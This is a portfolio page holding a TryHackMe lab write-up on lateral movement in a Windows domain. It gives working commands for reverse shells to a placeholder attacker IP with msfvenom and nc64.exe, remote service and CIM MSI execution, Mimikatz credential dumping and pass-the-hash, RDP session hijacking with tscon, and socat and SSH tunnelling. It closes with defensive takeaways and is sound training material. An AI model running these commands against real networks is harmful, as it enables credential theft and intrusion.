@@ -1,0 +1,332 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Lateral Movement and Pivoting: Anwar Jadbi</title>
+<meta name="description" content="Moving host to host with pass-the-hash, session hijacking and tunnels. A TryHackMe Active Directory writeup by Anwar Jadbi.">
+<meta property="og:title" content="Lateral Movement and Pivoting: Anwar Jadbi">
+<meta name="theme-color" content="#0053ee">
+<link rel="icon" href="favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="xp.css">
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <defs>
+    <linearGradient id="g-shield" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#5fd35f"/><stop offset=".55" stop-color="#2a9a2a"/><stop offset="1" stop-color="#16661a"/></linearGradient>
+    <linearGradient id="g-folder" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#ffe9a0"/><stop offset="1" stop-color="#f0b937"/></linearGradient>
+    <linearGradient id="g-blue" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#8fc0ff"/><stop offset="1" stop-color="#1d5fd8"/></linearGradient>
+  </defs>
+  <symbol id="i-logo" viewBox="0 0 48 48">
+    <path d="M24 2 43 8v15c0 12-8 19.5-19 23C13 42.5 5 35 5 23V8z" fill="url(#g-shield)" stroke="#fff" stroke-width="2.5"/>
+    <path d="M24 2 43 8v15c0 2-.2 3.8-.7 5.5C34 25 16 24 6 30 5.3 27.8 5 25.4 5 23V8z" fill="#fff" opacity=".18"/>
+    <text x="24" y="31" text-anchor="middle" font-family="Trebuchet MS, Segoe UI, sans-serif" font-style="italic" font-weight="700" font-size="19" fill="#fff" stroke="#0d4a10" stroke-width=".6">aj</text>
+  </symbol>
+  <symbol id="i-folder" viewBox="0 0 48 48">
+    <path d="M4 12a3 3 0 0 1 3-3h12l4 4h18a3 3 0 0 1 3 3v3H4z" fill="#e2a325"/>
+    <path d="M4 18h40v20a3 3 0 0 1-3 3H7a3 3 0 0 1-3-3z" fill="url(#g-folder)" stroke="#c98f16"/>
+    <path d="M6 20h36" stroke="#fff6cf" stroke-width="2"/>
+  </symbol>
+  <symbol id="i-note" viewBox="0 0 48 48">
+    <path d="M10 4h20l9 9v31H10z" fill="#fff" stroke="#8a9bb8" stroke-width="1.5"/>
+    <path d="M30 4v9h9" fill="#dfe8f7" stroke="#8a9bb8" stroke-width="1.5"/>
+    <path d="M15 20h18M15 25h18M15 30h18M15 35h12" stroke="#5a7bb5" stroke-width="2"/>
+    <rect x="6" y="2" width="12" height="7" rx="1.5" fill="#3d7be0"/>
+  </symbol>
+  <symbol id="i-user" viewBox="0 0 48 48">
+    <rect x="3" y="3" width="42" height="42" rx="7" fill="url(#g-blue)" stroke="#fff" stroke-width="2"/>
+    <circle cx="24" cy="19" r="8" fill="#fff"/>
+    <path d="M10 40c2-8 8-12 14-12s12 4 14 12z" fill="#fff"/>
+  </symbol>
+  <symbol id="i-info" viewBox="0 0 48 48">
+    <circle cx="24" cy="24" r="21" fill="url(#g-blue)" stroke="#fff" stroke-width="2"/>
+    <circle cx="24" cy="14" r="3.2" fill="#fff"/>
+    <path d="M20.5 21h6v15h3v3h-11v-3h3V24h-1z" fill="#fff"/>
+  </symbol>
+  <symbol id="i-mail" viewBox="0 0 48 48">
+    <rect x="4" y="10" width="40" height="28" rx="3" fill="#fff" stroke="#5a7bb5" stroke-width="2"/>
+    <path d="m5 12 19 15 19-15" fill="none" stroke="#5a7bb5" stroke-width="2"/>
+  </symbol>
+  <symbol id="i-gear" viewBox="0 0 48 48">
+    <path d="M24 6l3 5 6-1 1 6 5 3-3 5 3 5-5 3-1 6-6-1-3 5-3-5-6 1-1-6-5-3 3-5-3-5 5-3 1-6 6 1z" fill="#9aa6b8" stroke="#5d6778" stroke-width="1.5"/>
+    <circle cx="24" cy="24" r="6" fill="#eef1f6" stroke="#5d6778" stroke-width="1.5"/>
+  </symbol>
+  <symbol id="i-shield" viewBox="0 0 48 48">
+    <path d="M24 4 41 10v13c0 11-7 18-17 21C14 41 7 34 7 23V10z" fill="url(#g-blue)" stroke="#fff" stroke-width="2"/>
+    <path d="m16 24 6 6 11-12" fill="none" stroke="#fff" stroke-width="4" stroke-linecap="round" stroke-linejoin="round"/>
+  </symbol>
+  <symbol id="i-brain" viewBox="0 0 48 48">
+    <rect x="6" y="8" width="36" height="28" rx="4" fill="#2b2f3a" stroke="#5d6778" stroke-width="1.5"/>
+    <path d="M12 16l6 5-6 5M21 27h10" fill="none" stroke="#7cf07c" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"/>
+    <rect x="16" y="38" width="16" height="4" rx="1" fill="#9aa6b8"/>
+  </symbol>
+  <symbol id="i-target" viewBox="0 0 48 48">
+    <circle cx="24" cy="24" r="17" fill="#fff" stroke="#c8331c" stroke-width="4"/><circle cx="24" cy="24" r="9" fill="none" stroke="#c8331c" stroke-width="4"/>
+    <circle cx="24" cy="24" r="3" fill="#c8331c"/><path d="M24 2v9M24 37v9M2 24h9M37 24h9" stroke="#333" stroke-width="3" stroke-linecap="round"/>
+  </symbol>
+  <symbol id="i-net" viewBox="0 0 48 48">
+    <path d="M12 14l12 10 12-10M24 24v12" stroke="#3a6fd8" stroke-width="3" fill="none"/>
+    <rect x="4" y="6" width="16" height="12" rx="2" fill="#5b8def" stroke="#2148a8" stroke-width="2"/><rect x="28" y="6" width="16" height="12" rx="2" fill="#5b8def" stroke="#2148a8" stroke-width="2"/>
+    <rect x="16" y="32" width="16" height="12" rx="2" fill="#e0502b" stroke="#a13114" stroke-width="2"/>
+  </symbol>
+  <symbol id="i-key" viewBox="0 0 48 48">
+    <circle cx="15" cy="24" r="9" fill="#f5b731" stroke="#a87410" stroke-width="3"/><circle cx="15" cy="24" r="3" fill="#fff"/>
+    <path d="M24 24h20M38 24v8M44 24v6" stroke="#a87410" stroke-width="4" stroke-linecap="round"/>
+  </symbol>
+  <symbol id="i-min" viewBox="0 0 12 12"><path d="M2 9.5h6" stroke="#fff" stroke-width="2.4"/></symbol>
+  <symbol id="i-max" viewBox="0 0 12 12"><rect x="1.5" y="1.5" width="9" height="9" fill="none" stroke="#fff" stroke-width="1.4"/><path d="M1.5 2.5h9" stroke="#fff" stroke-width="2.6"/></symbol>
+  <symbol id="i-x" viewBox="0 0 12 12"><path d="M2 2l8 8M10 2l-8 8" stroke="#fff" stroke-width="2.2" stroke-linecap="round"/></symbol>
+</svg>
+
+<header class="top">
+  <div class="top__in">
+    <a class="brand" href="index.html" aria-label="Anwar Jadbi, home">
+      <img class="brand__sig" src="img/signature.png" alt="Anwar Jadbi" width="1304" height="383">
+    </a>
+    <nav class="nav" aria-label="Main">
+      <a href="index.html">Home</a>
+      <a href="projects.html">Projects</a>
+      <a href="writeups.html" aria-current="page">Writeups</a>
+      <a href="about.html">About</a>
+    </nav>
+  </div>
+</header>
+
+<nav class="desk" aria-label="Desktop shortcuts">
+  <a class="dicon" href="projects.html"><svg aria-hidden="true"><use href="#i-folder"/></svg>My Projects</a>
+  <a class="dicon" href="writeups.html"><svg aria-hidden="true"><use href="#i-note"/></svg>Writeups</a>
+  <a class="dicon" href="about.html"><svg aria-hidden="true"><use href="#i-user"/></svg>About me</a>
+  <a class="dicon" href="https://github.com/anwarj03"><img src="icons/github.svg" alt="" style="filter:invert(1) drop-shadow(1px 2px 1px rgba(0,0,0,.35))">GitHub</a>
+  <a class="dicon" href="https://www.linkedin.com/in/anwar-jadbi3/"><img src="icons/linkedin.svg" alt="">LinkedIn</a>
+  <a class="dicon" href="cv/Anwar_Jadbi_CV.pdf" target="_blank" rel="noopener" data-open="w-cv"><img src="icons/cv.svg" alt="">My CV</a>
+</nav>
+
+
+<main id="main">
+  <section class="win wu-win" data-task="Lateral Movement" aria-labelledby="t-wu">
+    <div class="win__bar"><svg class="win__icon" aria-hidden="true"><use href="#i-note"/></svg><h2 class="win__title" id="t-wu">Lateral Movement and Pivoting</h2><div class="win__ctl"></div></div>
+    <div class="win__menu" aria-hidden="true"><span>File</span><span>Edit</span><span>View</span><span>Favorites</span><span>Help</span></div>
+    <div class="win__addr" aria-hidden="true">Address <output>C:\Anwar\Writeups\Red Team\03-lateral-movement-pivoting.md</output></div>
+    <div class="win__body wu">
+      <nav class="wu__crumbs"><a href="writeups.html#red-team">&#9666; Red Team writeups</a><span>Active Directory series &middot; 3 of 4</span></nav>
+      <header class="wu__hero">
+        <h1>Lateral Movement and Pivoting</h1>
+        <p class="wu__meta"><b>Platform:</b> TryHackMe · <b>Module:</b> Active Directory · <b>Topic:</b> Moving between hosts in a Windows domain</p>
+        <ul class="wu__skills"><li>Remote service creation</li><li>WMI/CIM remote install</li><li>runas `/netonly`</li><li>Mimikatz (logon-session dump and pass-the-hash)</li><li>RDP session hijacking</li><li>SSH and socat port forwarding</li><li>Metasploit</li></ul>
+      </header>
+      <div class="wu__doc">
+<h2>Overview</h2>
+<p>Starting from a foothold on a domain-joined jump host, the goal of this room is to reach the rest of the network. Each host visited gives a new set of logged-on credentials, and each set opens the next host. The chain used here:</p>
+<ol>
+<li>Remote service creation with a payload dropped over SMB (lateral movement to a server as a privileged user).</li>
+<li>Remote MSI execution through CIM/WMI (a second user on a different host).</li>
+<li>Credential dumping with Mimikatz and pass-the-hash (a third user, then a local shell on another host).</li>
+<li>RDP session hijacking as SYSTEM.</li>
+<li>Port forwarding with <code>socat</code> and SSH tunnels to reach a host that is only reachable from inside the network.</li>
+</ol>
+<p>Flags and credential values from the lab are not reproduced here.</p>
+<hr />
+<h2>Setup</h2>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/001.webp" alt="Lateral movement room banner" loading="lazy" decoding="async"><figcaption>Lateral movement room banner</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/002.webp" alt="Lab network diagram" loading="lazy" decoding="async"><figcaption>Lab network diagram</figcaption></figure>
+<hr />
+<h2>Step 1: Remote Service Creation</h2>
+<p><strong>Goal:</strong> get code running as SYSTEM on a remote server using a user's network credentials.</p>
+<ol>
+<li>Build a Windows service executable with <code>msfvenom</code> and upload it to a share the target account can write to, using <code>smbclient</code>:
+   <code>bash
+   msfvenom -p windows/shell/reverse_tcp -f exe-service -o gotoyou.exe LHOST=&lt;attacker-ip&gt; LPORT=4444
+   smbclient -c 'put gotoyou.exe' -U &lt;user&gt; -W ZA '//&lt;target&gt;/admin$/'</code></li>
+<li>Start a Metasploit <code>multi/handler</code> listener for the matching payload.</li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/003.webp" alt="Building the service payload and uploading it to the admin share" loading="lazy" decoding="async"><figcaption>Building the service payload and uploading it to the admin share</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/004.webp" alt="Setting up the multi/handler listener in Metasploit" loading="lazy" decoding="async"><figcaption>Setting up the multi/handler listener in Metasploit</figcaption></figure>
+<ol start="3">
+<li>Get a shell with the target user's network identity. The jump host cannot reach the target directly, so the user's credentials were injected with <code>runas /netonly</code> and a <code>nc64.exe</code> reverse shell was started from that context:
+   <code>cmd
+   runas /netonly /user:ZA.TRYHACKME.COM\&lt;user&gt; "c:\tools\nc64.exe -e cmd.exe &lt;attacker-ip&gt; 4443"</code></li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/005.webp" alt="Listener waiting for the connection" loading="lazy" decoding="async"><figcaption>Listener waiting for the connection</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/006.webp" alt="runas /netonly launching a reverse shell as the target user" loading="lazy" decoding="async"><figcaption>runas /netonly launching a reverse shell as the target user</figcaption></figure>
+<ol start="4">
+<li>From that shell, create and start a service that runs the uploaded payload. The service was created with <code>sc.exe</code>, and when it already existed its binary path was changed with <code>sc config</code>:
+   <code>cmd
+   sc \\&lt;target&gt; create &lt;svc-name&gt; binPath= "%windir%\gotoyou.exe" start= auto
+   sc \\&lt;target&gt; config &lt;svc-name&gt; binPath= "%windir%\gotoyou.exe"
+   sc \\&lt;target&gt; start &lt;svc-name&gt;</code></li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/007.webp" alt="Creating and starting the service over the network" loading="lazy" decoding="async"><figcaption>Creating and starting the service over the network</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/008.webp" alt="Reconfiguring the existing service to run the payload" loading="lazy" decoding="async"><figcaption>Reconfiguring the existing service to run the payload</figcaption></figure>
+<ol start="5">
+<li>The service ran the payload, and the Metasploit handler received a session running as <code>nt authority\system</code>. From there the user's desktop and its flag file could be read.</li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/009.webp" alt="Metasploit session running as NT AUTHORITY\SYSTEM" loading="lazy" decoding="async"><figcaption>Metasploit session running as NT AUTHORITY\SYSTEM</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/010.webp" alt="Reading a file from the compromised user&#x27;s desktop" loading="lazy" decoding="async"><figcaption>Reading a file from the compromised user&#x27;s desktop</figcaption></figure>
+<p><strong>Why it works:</strong> remote service control needs local administrator rights on the target. A user who holds those rights on one server but was never meant to be on that server gives an easy path, and the <code>ADMIN$</code> share is writable with the same credentials.</p>
+<hr />
+<h2>Step 2: Remote MSI Install through CIM</h2>
+<p><strong>Goal:</strong> run code on another host without creating a service.</p>
+<p>The foothold account (another user on the jump host) injected a second user's credentials with <code>runas /netonly</code>, opened PowerShell from there, and opened a CIM session to the target. The <code>Win32_Product</code> class exposes an <code>Install</code> method that runs an MSI package on the remote system:</p>
+<pre><code class="language-powershell">$cred = New-Object System.Management.Automation.PSCredential $user, $pass
+$opt  = New-CimSessionOption -Protocol DCOM
+$sess = New-CimSession -ComputerName &lt;target&gt; -Credential $cred -SessionOption $opt
+Invoke-CimMethod -CimSession $sess -ClassName Win32_Product -MethodName Install `
+  -Arguments @{PackageLocation=&quot;C:\Windows\myinstaller.msi&quot;} -Options @{} -AllUser $false
+</code></pre>
+<p>The call returned <code>ReturnValue 0</code>, which means success. The MSI package carried a payload that connected back to the listener, which opened a shell as the second user. The flag on that user's desktop was read from the shell.</p>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/011.webp" alt="Remote MSI install through CIM and the resulting shell" loading="lazy" decoding="async"><figcaption>Remote MSI install through CIM and the resulting shell</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/012.webp" alt="Metasploit x64 handler receiving the second user&#x27;s shell" loading="lazy" decoding="async"><figcaption>Metasploit x64 handler receiving the second user&#x27;s shell</figcaption></figure>
+<hr />
+<h2>Step 3: Credential Dumping and Pass-the-Hash</h2>
+<p><strong>Goal:</strong> collect more credentials from memory on the jump host, then reuse them without knowing the plaintext password.</p>
+<ol>
+<li>Connect to the jump host as another user over SSH.</li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/013.webp" alt="SSH to the jump host" loading="lazy" decoding="async"><figcaption>SSH to the jump host</figcaption></figure>
+<ol start="2">
+<li>Run Mimikatz and elevate to SYSTEM:
+   <code>text
+   privilege::debug
+   token::elevate</code></li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/014.webp" alt="Mimikatz launched from the tools folder" loading="lazy" decoding="async"><figcaption>Mimikatz launched from the tools folder</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/015.webp" alt="privilege::debug and token::elevate succeeding, and an SAM dump" loading="lazy" decoding="async"><figcaption>privilege::debug and token::elevate succeeding, and an SAM dump</figcaption></figure>
+<ol start="3">
+<li><code>sekurlsa::msv</code> lists every logon session on the host, with the NTLM hash for each account that has a session. Among them was a Tier 1 admin account that had signed in to this jump host.</li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/016.webp" alt="sekurlsa::msv listing logon sessions and NTLM hashes" loading="lazy" decoding="async"><figcaption>sekurlsa::msv listing logon sessions and NTLM hashes</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/017.webp" alt="NTLM and SHA1 values for the target account" loading="lazy" decoding="async"><figcaption>NTLM and SHA1 values for the target account</figcaption></figure>
+<ol start="4">
+<li>Revert the token to the original user before the next step, using <code>token::revert</code>.</li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/018.webp" alt="Reverting the Mimikatz token" loading="lazy" decoding="async"><figcaption>Reverting the Mimikatz token</figcaption></figure>
+<ol start="5">
+<li><strong>Pass-the-hash:</strong> <code>sekurlsa::pth</code> starts a new process whose network authentication uses the captured NTLM hash. Here it launched a reverse shell back to a listener, so every network connection from that process was made as the admin.</li>
+</ol>
+<p><code>text
+   sekurlsa::pth /user:&lt;admin&gt; /domain:&lt;domain&gt; /ntlm:&lt;hash&gt; /run:"c:\tools\nc64.exe -e cmd.exe &lt;attacker-ip&gt; 5555"</code></p>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/019.webp" alt="sekurlsa::pth launching a process with the admin&#x27;s hash" loading="lazy" decoding="async"><figcaption>sekurlsa::pth launching a process with the admin&#x27;s hash</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/020.webp" alt="Listener receiving the shell as the admin account" loading="lazy" decoding="async"><figcaption>Listener receiving the shell as the admin account</figcaption></figure>
+<ol start="6">
+<li>From that shell, WinRS ran a command on another host as the admin:
+   <code>cmd
+   winrs.exe -r:&lt;target&gt; cmd</code></li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/021.webp" alt="WinRS command execution on the second host" loading="lazy" decoding="async"><figcaption>WinRS command execution on the second host</figcaption></figure>
+<p><strong>Why it works:</strong> NTLM authentication accepts the hash itself, so a captured hash is as good as the password for network logons. Defenders should watch for <code>lsass</code> access and unusual WinRS or PsExec activity.</p>
+<hr />
+<h2>Step 4: RDP Session Hijacking</h2>
+<p><strong>Goal:</strong> take over an existing RDP session belonging to another user, without that user's password.</p>
+<ol>
+<li>Connect to the jump host by RDP with FreeRDP from Kali.</li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/022.webp" alt="FreeRDP session to the jump host" loading="lazy" decoding="async"><figcaption>FreeRDP session to the jump host</figcaption></figure>
+<ol start="2">
+<li>Open an elevated command prompt. Run <code>PsExec64.exe -s cmd.exe</code> to get a SYSTEM shell. Accept the Sysinternals EULA on first run.</li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/023.webp" alt="PsExec64 launching a SYSTEM command prompt" loading="lazy" decoding="async"><figcaption>PsExec64 launching a SYSTEM command prompt</figcaption></figure>
+<ol start="3">
+<li>From the SYSTEM shell, list the sessions with <code>query user</code>, then attach to another user's session with <code>tscon</code>. No password is required when the caller is SYSTEM:
+   <code>cmd
+   query user
+   tscon 3 /dest:rdp-tcp#73</code></li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/024.webp" alt="query user output and the tscon command" loading="lazy" decoding="async"><figcaption>query user output and the tscon command</figcaption></figure>
+<ol start="4">
+<li>The hijacked session shows the other user's desktop. The desktop contained a file that was read as proof of access.</li>
+</ol>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/025.webp" alt="Desktop of the hijacked session" loading="lazy" decoding="async"><figcaption>Desktop of the hijacked session</figcaption></figure>
+<p><strong>Why it works:</strong> <code>tscon</code> is a built-in tool, and a SYSTEM caller can attach to any session without knowing its password. Monitoring for <code>tscon</code> and <code>query user</code> runs from unexpected accounts helps detect it.</p>
+<hr />
+<h2>Step 5: Pivoting into the Internal Network</h2>
+<p>Some hosts were not reachable from Kali. The pivot used the jump host as a relay.</p>
+<p><strong>Forwarding RDP with socat.</strong> From an SSH session on the jump host, <code>socat</code> listened on a local port and forwarded it to the RDP service on an internal server, so Kali could RDP into that server through the jump host:</p>
+<pre><code class="language-cmd">socat TCP4-LISTEN:1338,fork TCP4:&lt;internal-server&gt;:3389
+</code></pre>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/026.webp" alt="SSH session and socat command on the jump host" loading="lazy" decoding="async"><figcaption>SSH session and socat command on the jump host</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/027.webp" alt="socat listener forwarding the RDP port" loading="lazy" decoding="async"><figcaption>socat listener forwarding the RDP port</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/028.webp" alt="FreeRDP connecting through the forwarded port to the internal server" loading="lazy" decoding="async"><figcaption>FreeRDP connecting through the forwarded port to the internal server</figcaption></figure>
+<p><strong>Forwarding with SSH tunnels.</strong> A tunnel-only account was created on Kali (<code>/bin/true</code> as the shell, so it cannot log in interactively), and SSH was enabled for it:</p>
+<pre><code class="language-bash">sudo systemctl enable --now ssh
+sudo useradd tunneluser -m -d /home/tunneluser -s /bin/true
+</code></pre>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/029.webp" alt="Enabling SSH on Kali and creating a tunnel-only account" loading="lazy" decoding="async"><figcaption>Enabling SSH on Kali and creating a tunnel-only account</figcaption></figure>
+<p>From the jump host, an SSH session to Kali combined a reverse forward with local forwards. The reverse forward published a port on Kali that leads back into the internal network, and the local forwards bring the exploit's ports back to Kali:</p>
+<pre><code class="language-bash">ssh tunneluser@&lt;attacker-ip&gt; -R 8888:&lt;internal-host&gt;:80 -L '*:6666:127.0.0.1:6666' -L '*:7878:127.0.0.1:7878' -N
+</code></pre>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/030.webp" alt="SSH tunnel set up from the jump host" loading="lazy" decoding="async"><figcaption>SSH tunnel set up from the jump host</figcaption></figure>
+<p><strong>Exploitation through the tunnel.</strong> With the tunnels in place, the Metasploit module <code>exploit/windows/http/rejetto_hfs_exec</code> was pointed at the forwarded port. It delivered a payload to the internal HFS web server, and the callback returned a shell on that server.</p>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/031.webp" alt="Metasploit exploit running through the forwarded ports and returning a session" loading="lazy" decoding="async"><figcaption>Metasploit exploit running through the forwarded ports and returning a session</figcaption></figure>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/032.webp" alt="Shell on the internal server" loading="lazy" decoding="async"><figcaption>Shell on the internal server</figcaption></figure>
+<hr />
+<h2>Step 6: Network Map</h2>
+<p>The network diagram at the end of the room shows the hosts compromised along the chain.</p>
+<figure class="wu__fig"><img src="img/wu/03-lateral-movement-pivoting/033.webp" alt="Final network map with compromised hosts" loading="lazy" decoding="async"><figcaption>Final network map with compromised hosts</figcaption></figure>
+<hr />
+<h2>Takeaways</h2>
+<ul>
+<li>Lateral movement usually depends on <strong>credentials sitting in memory</strong> on hosts that users log in to. Every interactive logon on a jump host or server is a potential source.</li>
+<li><strong>Local admin on one box is not isolated.</strong> Service creation and CIM install both reuse the same network credentials.</li>
+<li><strong>Session hijacking and tunnels</strong> keep working even when no password is known, because SYSTEM can attach to any session and SSH can carry any port.</li>
+<li><strong>Defenses:</strong> Credential Guard and LSA protection to protect LSASS, restricting local admin and tiered administration so admin accounts never log on to lower-tier hosts, disabling unnecessary remote management (WinRM, WMI/DCOM, PsExec-style service creation), and monitoring for <code>tscon</code>, unusual service creation, and SSH sessions from servers.</li>
+</ul>
+<nav class="wu__pager"><a href="wu-enumerating-ad.html">&#9666; Enumerating AD</a><a href="wu-exploiting-ad.html">Exploiting AD &#9656;</a></nav>
+      </div>
+    </div>
+    <div class="win__status" aria-hidden="true"><span>3 of 4</span><span>Red Team</span></div>
+  </section>
+</main>
+
+
+<!-- CV viewer: opens from the My CV desktop icon -->
+<section class="win win--app" id="w-cv" aria-labelledby="t-cv" data-task="My CV" data-app hidden>
+  <div class="win__bar">
+    <svg class="win__icon" aria-hidden="true"><use href="#i-note"/></svg>
+    <h2 class="win__title" id="t-cv">Anwar_Jadbi_CV.pdf</h2>
+    <div class="win__ctl"></div>
+  </div>
+  <div class="win__addr cvwin__tools">
+    <span aria-hidden="true">Address</span><output aria-hidden="true">C:\Anwar\My CV\Anwar_Jadbi_CV.pdf</output>
+    <a class="btn btn--sm" href="cv/Anwar_Jadbi_CV.pdf" download>Download</a>
+    <a class="btn btn--sm" href="cv/Anwar_Jadbi_CV.pdf" target="_blank" rel="noopener">Open in new tab</a>
+  </div>
+  <div class="win__body cvwin__body">
+    <img class="cvwin__page" alt="Anwar Jadbi CV, page 1" width="1600" height="2263" data-src="cv/page-1.webp">
+  </div>
+</section>
+
+
+<!-- start menu -->
+<div class="menu" id="startmenu" hidden>
+  <div class="menu__head"><span class="menu__pic"><svg aria-hidden="true"><use href="#i-user"/></svg></span>Anwar Jadbi</div>
+  <div class="menu__cols">
+    <ul>
+      <li><a href="projects.html"><svg aria-hidden="true"><use href="#i-folder"/></svg><span><b>Projects</b><small>Labs and tools</small></span></a></li>
+      <li><a href="writeups.html"><svg aria-hidden="true"><use href="#i-note"/></svg><span><b>Writeups</b><small>CTFs and notes</small></span></a></li>
+      <li><a href="about.html"><svg aria-hidden="true"><use href="#i-user"/></svg><span><b>About</b><small>Who I am</small></span></a></li>
+    </ul>
+    <ul class="menu__right">
+      <li><a href="mailto:anwarjadbi1@gmail.com"><svg aria-hidden="true"><use href="#i-mail"/></svg>Email</a></li>
+      <li><a href="https://www.linkedin.com/in/anwar-jadbi3/"><img src="icons/linkedin.svg" alt="">LinkedIn</a></li>
+      <li><a href="https://github.com/anwarj03"><img src="icons/github.svg" alt="">GitHub</a></li>
+      <li><a href="https://tryhackme.com/p/Mr.4nw4r"><img src="icons/tryhackme.svg" alt="">TryHackMe</a></li>
+    </ul>
+  </div>
+  <div class="menu__foot"><span>© 2026 Anwar Jadbi</span></div>
+</div>
+
+<div class="taskbar">
+  <button class="start" type="button" aria-expanded="false" aria-controls="startmenu">start</button>
+  <div class="tasks" aria-label="Open windows"></div>
+  <div class="tray">
+    <a href="https://github.com/anwarj03" aria-label="GitHub"><img src="icons/github.svg" alt=""></a>
+    <a href="https://www.linkedin.com/in/anwar-jadbi3/" aria-label="LinkedIn"><img src="icons/linkedin.svg" alt=""></a>
+    <time id="clock"></time>
+  </div>
+</div>
+
+<script src="xp.js"></script>
+</body>
+</html>
